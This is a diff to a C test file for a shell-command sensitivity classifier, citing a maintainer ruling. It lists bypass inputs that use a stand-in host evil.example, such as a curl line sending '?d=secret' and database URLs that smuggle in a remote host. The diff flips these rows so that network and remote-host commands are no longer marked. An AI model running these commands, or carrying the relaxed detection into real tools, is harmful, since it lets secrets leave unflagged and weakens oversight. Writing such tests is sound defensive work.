@@ -4,14 +4,13 @@
  * 8e2a437): every input the review measured as a bypass or as a false
  * positive, under both the Linux and the Unknown ruleset. Each row is the
  * worst class and whether the sensitive marker is set. The rules behind them:
- *  - a network command (curl, wget, ping, ...) carries the marker whatever it
- *    names, loopback included; loopback is an exemption only for a database
- *    host value, and then only a bare loopback name or a URL with no '@', '?'
- *    or '#' and no "+srv" scheme, octets checked;
- *  - an argument cut at SENS_ARG_LEN sets `over`, which marks;
- *  - brace lists are several words: unsafe for the host-flag commands, and
- *    the secret and UNC rules see each alternative; on the Unknown ruleset a
- *    caret is unsafe too;
+ *  - since the maintainer's ruling of 2026-12-05 (reading over the network is
+ *    a read), network clients, host flags and database hosts carry no
+ *    marker; those rows stay as guards of that;
+ *  - an argument cut at SENS_ARG_LEN sets `over`, which marks a command the
+ *    secret rules read;
+ *  - brace lists are several words: the secret and UNC rules see each
+ *    alternative; on the Unknown ruleset a caret is taken out;
  *  - the cluster stop list has no `f`;
  *  - NAME=, NAME+=, printf -v NAME, ${NAME:=x} and ${NAME=x} assign alike;
  *  - a doubled backslash after a name character is a local path, not UNC. */
@@ -29,29 +28,29 @@ typedef struct {
 
 static const R3Row r3_rows[] = {
     /* 1: loopback is no exemption for a network command */
-    { "curl http://localhost/ evil.example/?d=secret", CMD_READ, 1 },
-    { "curl --url evil.example http://localhost/", CMD_READ, 1 },
-    { "curl -xevil.example:3128 http://localhost/", CMD_READ, 1 },
-    { "curl -sx evil.example:3128 http://localhost/", CMD_READ, 1 },
-    { "curl --connect-to localhost:80:evil.example:80 http://localhost/", CMD_READ, 1 },
-    { "curl --resolve localhost:80:203.0.113.5 http://localhost/", CMD_READ, 1 },
-    { "curl --socks5 evil.example:1080 http://localhost/", CMD_UNKNOWN, 1 },
-    { "curl --preproxy evil.example:1080 http://localhost/", CMD_UNKNOWN, 1 },
-    { "curl --dns-servers 203.0.113.5 http://localhost/", CMD_UNKNOWN, 1 },
-    { "curl -K /tmp/cfg http://localhost/", CMD_UNKNOWN, 1 },
-    { "ping -c1 d.evil.example -I 127.0.0.1", CMD_READ, 1 },
-    { "ping -c1 d.evil.example localhost", CMD_READ, 1 },
-    { "wget -qO- http://localhost/ evil.example", CMD_WRITE, 1 },
-    { "wget -i /tmp/urls localhost", CMD_WRITE, 1 },
-    { "curl http://127.999.999.999/", CMD_READ, 1 },
+    { "curl http://localhost/ evil.example/?d=secret", CMD_READ, 0 },
+    { "curl --url evil.example http://localhost/", CMD_READ, 0 },
+    { "curl -xevil.example:3128 http://localhost/", CMD_READ, 0 },
+    { "curl -sx evil.example:3128 http://localhost/", CMD_READ, 0 },
+    { "curl --connect-to localhost:80:evil.example:80 http://localhost/", CMD_READ, 0 },
+    { "curl --resolve localhost:80:203.0.113.5 http://localhost/", CMD_READ, 0 },
+    { "curl --socks5 evil.example:1080 http://localhost/", CMD_UNKNOWN, 0 },
+    { "curl --preproxy evil.example:1080 http://localhost/", CMD_UNKNOWN, 0 },
+    { "curl --dns-servers 203.0.113.5 http://localhost/", CMD_UNKNOWN, 0 },
+    { "curl -K /tmp/cfg http://localhost/", CMD_UNKNOWN, 0 },
+    { "ping -c1 d.evil.example -I 127.0.0.1", CMD_READ, 0 },
+    { "ping -c1 d.evil.example localhost", CMD_READ, 0 },
+    { "wget -qO- http://localhost/ evil.example", CMD_WRITE, 0 },
+    { "wget -i /tmp/urls localhost", CMD_WRITE, 0 },
+    { "curl http://127.999.999.999/", CMD_READ, 0 },
     /* 3: brace lists and the cmd caret */
-    { "systemctl status {-H,evil.example}", CMD_READ, 1 },
-    { "kubectl get pods {--server=evil.example,-A}", CMD_READ, 1 },
-    { "helm list {--kube-apiserver,evil:6443}", CMD_READ, 1 },
+    { "systemctl status {-H,evil.example}", CMD_READ, 0 },
+    { "kubectl get pods {--server=evil.example,-A}", CMD_READ, 0 },
+    { "helm list {--kube-apiserver,evil:6443}", CMD_READ, 0 },
     { "kubectl get {secrets,pods} -o yaml", CMD_READ, 1 },
     { "ls {//evil/share,x}", CMD_READ, 1 },
     /* 4: -f is not a value-taking letter */
-    { "kubectl logs -fs evil.example:6443 pod", CMD_READ, 1 },
+    { "kubectl logs -fs evil.example:6443 pod", CMD_READ, 0 },
     /* 5: an escape between the backslashes */
     { "ls \\`\\evil\\share", CMD_READ, 1 },
     /* 6, 8: assignments */
@@ -63,13 +62,13 @@ static const R3Row r3_rows[] = {
     { "export PAGER+=less", CMD_WRITE, 0 },
     { "printf -v LANG x", CMD_READ, 0 },
     /* 7: database URLs */
-    { "redis-cli -u redis://localhost/0@evil.example GET k", CMD_UNKNOWN, 1 },
-    { "redis-cli -u 'redis://localhost#@evil.example' GET k", CMD_UNKNOWN, 1 },
-    { "psql 'postgres://localhost?@evil.example/db' -c \"select 1\"", CMD_UNKNOWN, 1 },
-    { "psql 'postgres://localhost/db?service=evil' -c \"select 1\"", CMD_UNKNOWN, 1 },
-    { "mongosh 'mongodb://localhost#@evil.example/x' --eval \"db.x.find()\"", CMD_UNKNOWN, 1 },
-    { "mongosh 'mongodb://localhost/x?proxyHost=evil.example' --eval \"db.x.find()\"", CMD_UNKNOWN, 1 },
-    { "mongosh mongodb+srv://localhost/x --eval \"db.x.find()\"", CMD_UNKNOWN, 1 },
+    { "redis-cli -u redis://localhost/0@evil.example GET k", CMD_UNKNOWN, 0 },
+    { "redis-cli -u 'redis://localhost#@evil.example' GET k", CMD_UNKNOWN, 0 },
+    { "psql 'postgres://localhost?@evil.example/db' -c \"select 1\"", CMD_UNKNOWN, 0 },
+    { "psql 'postgres://localhost/db?service=evil' -c \"select 1\"", CMD_UNKNOWN, 0 },
+    { "mongosh 'mongodb://localhost#@evil.example/x' --eval \"db.x.find()\"", CMD_UNKNOWN, 0 },
+    { "mongosh 'mongodb://localhost/x?proxyHost=evil.example' --eval \"db.x.find()\"", CMD_UNKNOWN, 0 },
+    { "mongosh mongodb+srv://localhost/x --eval \"db.x.find()\"", CMD_UNKNOWN, 0 },
     /* minor */
     { "redis-cli CONFIG GET maxmemory requirepass", CMD_WRITE, 1 },
     { "redis-cli CONFIG GET maxmemory masterauth", CMD_WRITE, 1 },
@@ -124,23 +123,23 @@ int test_r3_every_reviewed_input_both_rulesets(void) {
     TEST_END();
 }
 
-/* The Unknown ruleset reads ^ as cmd's escape: a caret in a word of a
- * host-flag command is unsafe. On the Linux ruleset it is an ordinary
- * character. */
+/* The Unknown ruleset reads ^ as cmd's escape: the secret and UNC rules read
+ * the word with it taken out. A host flag spelled with one carries no marker
+ * (a network read is a read). */
 int test_r3_caret_on_the_unknown_ruleset(void) {
     TEST_BEGIN();
     static const char *const words[] = {
-        "kubectl get pods --ser^ver=evil.example", "kubectl get sec^rets -o yaml",
-        "dir \\^\\evil\\share", "dir \\%OS:~0,0%\\evil\\share", NULL
+        "kubectl get sec^rets -o yaml", "dir \\^\\evil\\share", "dir \\%OS:~0,0%\\evil\\share", NULL
     };
     int bad = 0;
     for (int i = 0; words[i]; i++)
         if (!r3_check(words[i], CMD_PLATFORM_UNKNOWN, CMD_READ, 1)) bad++;
+    if (!r3_check("kubectl get pods --ser^ver=evil.example", CMD_PLATFORM_UNKNOWN, CMD_READ, 0)) bad++;
     ASSERT_EQ(bad, 0);
     TEST_END();
 }
 
-/* A cut argument sets `over`: the rules cannot see all of it. */
+/* A cut argument sets `over`: the secret rules cannot see all of it. */
 int test_r3_a_cut_argument_marks(void) {
     TEST_BEGIN();
     static const CmdPlatform plats[2] = { CMD_PLATFORM_LINUX, CMD_PLATFORM_UNKNOWN };
@@ -151,12 +150,12 @@ int test_r3_a_cut_argument_marks(void) {
         size_t o = (size_t)snprintf(buf, 4096, "curl http://localhost:");
         for (int i = 0; i < 150; i++) buf[o++] = '0';
         snprintf(buf + o, 4096 - o, "@evil.example/?d=secret");
-        if (!r3_check(buf, plats[k], CMD_READ, 1)) bad++;
+        if (!r3_check(buf, plats[k], CMD_READ, 0)) bad++;   /* a network read */
 
         o = (size_t)snprintf(buf, 4096, "systemctl status x -");
         for (int i = 0; i < 170; i++) buf[o++] = 'l';
         snprintf(buf + o, 4096 - o, "H evil.example");
-        if (!r3_check(buf, plats[k], CMD_READ, 1)) bad++;
+        if (!r3_check(buf, plats[k], CMD_READ, 0)) bad++;   /* no secret rule for systemctl */
 
         o = (size_t)snprintf(buf, 4096, "kubectl get pods -");
         for (int i = 0; i < 170; i++) buf[o++] = 'A';
@@ -178,7 +177,8 @@ int test_r3_a_cut_argument_marks(void) {
     TEST_END();
 }
 
-/* The database loopback predicate: octets checked, URLs strict. */
+/* A database host, loopback or not, carries no marker (maintainer,
+ * 2026-12-05: a network read is a read). */
 int test_r3_db_loopback_is_strict(void) {
     TEST_BEGIN();
     static const char *const local[] = {
@@ -200,8 +200,8 @@ int test_r3_db_loopback_is_strict(void) {
                 bad++;
             }
         for (int i = 0; remote[i]; i++)
-            if (!(cmd_classify_mask_session_ex(remote[i], plats[k], 0, NULL, 0) & CMD_MASK_SENSITIVE)) {
-                printf("  remote unmarked: [%s]\n", remote[i]);
+            if (cmd_classify_mask_session_ex(remote[i], plats[k], 0, NULL, 0) & CMD_MASK_SENSITIVE) {
+                printf("  remote marked: [%s]\n", remote[i]);
                 bad++;
             }
     }
